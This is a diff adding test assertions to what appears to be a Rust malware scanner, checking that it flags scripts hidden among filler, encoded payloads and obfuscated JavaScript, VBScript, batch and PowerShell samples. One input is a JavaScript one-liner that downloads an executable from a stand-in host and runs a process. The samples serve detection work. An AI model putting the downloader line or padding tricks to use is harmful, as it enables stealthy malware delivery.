@@ -2481,6 +2481,23 @@ fn hidden_and_node_scripts_are_flagged() {
     let sums = |n: usize| "x=parseInt('1ab')/2+".repeat(n);
     assert!(hit(sums(60).as_bytes(), ".js", made) && !hit(sums(20).as_bytes(), ".js", made));
     assert!(hit("\\u0041".repeat(1200).as_bytes(), ".js", made) && !hit("\\u0441".repeat(1200).as_bytes(), ".js", made)); // Cyrillic text is fine
+    let padded = |line: &str, rest: &str| format!("{}var a = new ActiveXObject('x'); WScript.Quit();{rest}", line.repeat((1 << 20) / line.len() + 1));
+    assert!(hit(padded("// nothing here at all\n", "").as_bytes(), ".js", "among filler"));
+    assert!(!hit(padded("// nothing here at all\n", "module.exports = a").as_bytes(), ".js", "among filler"));
+    assert!(hit(padded("// module.exports, require(x)\n", "").as_bytes(), ".js", "among filler")); // said by the filler itself
+    assert!(hit(padded("<p>the same line of nothing</p>\n", "").as_bytes(), ".hta", "among filler"));
+    let wide = format!("var a = new ActiveXObject('x'); WScript.Quit();\nb = [\n'{}'];", "k3J9 ".repeat(60_000));
+    assert!(hit(wide.as_bytes(), ".js", "among filler") && !hit(wide.replace("WScript", "Host").as_bytes(), ".js", "among filler"));
+    let carried = |mark: &str| format!("@echo off\n{}exit", format!("{mark}{}\n", "k3J9".repeat(16)).repeat(2000));
+    assert!(hit(carried("::").as_bytes(), ".bat", runs) && hit(carried("").as_bytes(), ".bat", runs) && !hit(carried("echo ").as_bytes(), ".bat", runs));
+    assert!(hit("k".repeat(100_001).as_bytes(), ".hta", made));
+    let code: String = (0..60_000).map(|i| format!("call(something, {i});\n")).collect();
+    assert!(!hit(padded("// nothing here at all\n", &code).as_bytes(), ".js", "among filler"));
+    let texts = |line: &str| line.repeat(400);
+    assert!(hit(texts(&format!("a=\"{}\"\nb.add a\n", "k3J9".repeat(20))).as_bytes(), ".vbs", runs));
+    assert!(!hit(texts("If Len(name) > 0 Then WScript.Echo \"The file was not found, please try it again\"\n").as_bytes(), ".vbs", runs));
+    assert!(hit(format!("[byte[]] $a = {}0", "0x4d,90,".repeat(20_000)).as_bytes(), ".ps1", runs));
+    assert!(hit(b"require('https').get('https://x.example/a.exe',r=>r.pipe(f));require('child_process').exec(p)", ".js", "Downloads and runs a program"));
     let junk = format!("{}eval(x)", "// Tandkdet obligates overen\n".repeat(1200));
     assert!(hit(junk.as_bytes(), ".js", made) && !hit(junk.replace("eval(x)", "document.eval(x)").as_bytes(), ".js", made));
     let map = format!("eval(x)\n//# sourceMappingURL=data:application/json;base64,{}", "eyJ2".repeat(10_000));
